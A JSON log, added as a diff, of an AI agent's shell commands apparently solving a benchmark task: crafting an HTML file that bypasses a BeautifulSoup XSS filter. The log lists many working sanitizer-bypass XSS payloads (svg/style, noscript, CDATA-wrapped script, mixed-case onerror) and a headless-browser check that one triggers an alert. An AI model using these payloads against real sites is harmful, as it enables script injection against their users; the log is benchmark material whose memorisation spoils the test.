@@ -1,0 +1,64 @@
+{
+  "harness": "dsh",
+  "provider": "opencode-go",
+  "model": "opencode-go/deepseek-v4.1-flash#high",
+  "root_session_id": "session-9933af99-26d9-480a-8573-44b746016473",
+  "tool_events": [
+    {
+      "tool": "bash",
+      "command": "tbench-exec \"ls -la /app && echo '---' && cat /app/filter.py\""
+    },
+    {
+      "tool": "bash",
+      "command": "tbench-exec \"cat /app/test_outputs.py\""
+    },
+    {
+      "tool": "bash",
+      "command": "tbench-exec \"ls -la /tests; cmp /tests/filter.py /app/filter.py && echo SAME\""
+    },
+    {
+      "tool": "bash",
+      "command": "tbench-exec \"python3 - <<'PY'\nfrom bs4 import BeautifulSoup\npayloads = [\n '<svg><style><img src=x onerror=alert(1)></style></svg>',\n '<math><mtext><table><mglyph><style><!--</style><img title=\\\"--><img src=1 onerror=alert(1)>\\\">',\n '<noscript><p title=\\\"</noscript><img src=x onerror=alert(1)>\\\">',\n '<svg><style><a id=\\\"</style><img src=1 onerror=alert(1)>\\\"></a></style></svg>',\n]\nfor p in payloads:\n s=BeautifulSoup(p,'html.parser')\n for x in s('script'): x.decompose()\n for b in ['frame','iframe','object','embed']:\n  for f in s(b): f.decompose()\n for tag in s.find_all(True):\n  for a in list(tag.attrs):\n   if a.startswith('on'): del tag.attrs[a]\n print('IN :',p)\n print('OUT:',str(s))\n print()\nPY\""
+    },
+    {
+      "tool": "bash",
+      "command": "tbench-exec \"python3 - <<'PY'\nfrom bs4 import BeautifulSoup\nfor p in ['<img src=x oNerror=alert(1)>','<svg onLoad=alert(1)>','<body onLoad=alert(1)>','<img src=x oNeRrOr=alert(1)>']:\n s=BeautifulSoup(p,'html.parser')\n for tag in s.find_all(True):\n  for a in list(tag.attrs):\n   if a.startswith('on'): del tag.attrs[a]\n print('OUT:',str(s))\nPY\""
+    },
+    {
+      "tool": "bash",
+      "command": "tbench-exec \"python3 - <<'PY'\nimport bs4, sys\nprint('bs4', bs4.__version__)\nfrom bs4.builder import _htmlparser\nimport inspect\nprint(_htmlparser.HTMLParser.CDATA_CONTENT_ELEMENTS if hasattr(_htmlparser.HTMLParser,'CDATA_CONTENT_ELEMENTS') else 'no attr')\nprint(inspect.getsource(_htmlparser.HTMLParser))\nPY\""
+    },
+    {
+      "tool": "bash",
+      "command": "tbench-exec \"python3 - <<'PY'\nfrom bs4 import BeautifulSoup\npayloads = [\n '<svg><![CDATA[<script>alert(1)</script>]]></svg>',\n '<math><![CDATA[<img src=x onerror=alert(1)>]]></math>',\n '<textarea><img src=x onerror=alert(1)></textarea>',\n '<title><img src=x onerror=alert(1)></title>',\n '<xmp><img src=x onerror=alert(1)></xmp>',\n '<plaintext><img src=x onerror=alert(1)>',\n '<style><img src=x onerror=alert(1)></style>',\n '<noscript><script>alert(1)</script></noscript>',\n]\nfor p in payloads:\n s=BeautifulSoup(p,'html.parser')\n for x in s('script'): x.decompose()\n for b in ['frame','iframe','object','embed']:\n  for f in s(b): f.decompose()\n for tag in s.find_all(True):\n  for a in list(tag.attrs):\n   if a.startswith('on'): del tag.attrs[a]\n print('IN :',p)\n print('OUT:',str(s))\n print()\nPY\""
+    },
+    {
+      "tool": "bash",
+      "command": "tbench-exec \"python3 - <<'PY'\nfrom bs4 import BeautifulSoup\nfor p in [\n '<![CDATA[><script>alert(1)</script>]]>',\n '<div><![CDATA[><script>alert(1)</script>]]></div>',\n '<![CDATA[foo><img src=x onerror=alert(1)>]]>',\n '<![CDATA[><img src=x onerror=alert(1)>]]>',\n]:\n s=BeautifulSoup(p,'html.parser')\n for x in s('script'): x.decompose()\n for b in ['frame','iframe','object','embed']:\n  for f in s(b): f.decompose()\n for tag in s.find_all(True):\n  for a in list(tag.attrs):\n   if a.startswith('on'): del tag.attrs[a]\n print('IN :',p)\n print('OUT:',str(s))\n print()\nPY\""
+    },
+    {
+      "tool": "bash",
+      "command": "tbench-exec \"ls -la /; ls -la /tests 2>&1 || true; which chromium chromedriver python python3; cat /app/test_outputs.py | head -5\""
+    },
+    {
+      "tool": "bash",
+      "command": "tbench-exec \"python3 - <<'PY'\nfrom pathlib import Path\nPath('/app/out.html').write_text('<![CDATA[><script>alert(1)</script>]]>')\nPY\ncp /app/out.html /tmp/test_filtered.html\npython /app/filter.py /tmp/test_filtered.html\necho '--- filtered ---'\ncat /tmp/test_filtered.html\necho\npython3 - <<'PY'\nfrom selenium import webdriver\nfrom selenium.webdriver.chrome.options import Options\nfrom selenium.webdriver.chrome.service import Service\nfrom selenium.webdriver.support.ui import WebDriverWait\nfrom selenium.webdriver.support import expected_conditions as EC\nfrom selenium.common.exceptions import TimeoutException\nopts=Options()\nfor a in ['--headless','--no-sandbox','--disable-dev-shm-usage','--disable-gpu','--window-size=1920,1080']:\n    opts.add_argument(a)\nopts.binary_location='/usr/bin/chromium'\nd=None\ntry:\n    d=webdriver.Chrome(service=Service('/usr/bin/chromedriver'),options=opts)\n    d.get('file:///tmp/test_filtered.html')\n    WebDriverWait(d,5).until(EC.alert_is_present())\n    al=d.switch_to.alert\n    print('ALERT:', repr(al.text))\n    al.accept()\nexcept TimeoutException:\n    print('NO ALERT')\nfinally:\n    if d: d.quit()\nPY\""
+    },
+    {
+      "tool": "bash",
+      "command": "tbench-exec \"mkdir -p /tests && cp /app/filter.py /tests/filter.py && cd /app && python3 test_outputs.py && echo '--- out.html ---' && cat /app/out.html\""
+    },
+    {
+      "tool": "bash",
+      "command": "tbench-exec \"cd /app && python3 -m pytest -q test_outputs.py\""
+    },
+    {
+      "tool": "bash",
+      "command": "tbench-exec \"cd /app && python3 -c 'import test_outputs; test_outputs.test_out_html_bypasses_filter()'\""
+    }
+  ],
+  "breakdown_sec": {
+    "total": 47.647,
+    "async_detached_count": 0
+  }
+}
